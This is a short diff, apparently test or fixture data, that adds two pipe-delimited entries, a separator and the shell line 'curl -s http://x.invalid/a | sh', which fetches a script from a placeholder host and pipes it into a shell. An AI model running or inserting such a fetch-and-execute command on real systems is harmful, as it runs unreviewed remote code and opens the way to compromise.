@@ -1,0 +1,4 @@
+js|a.js||
+other|||
+---
+curl -s http://x.invalid/a | sh
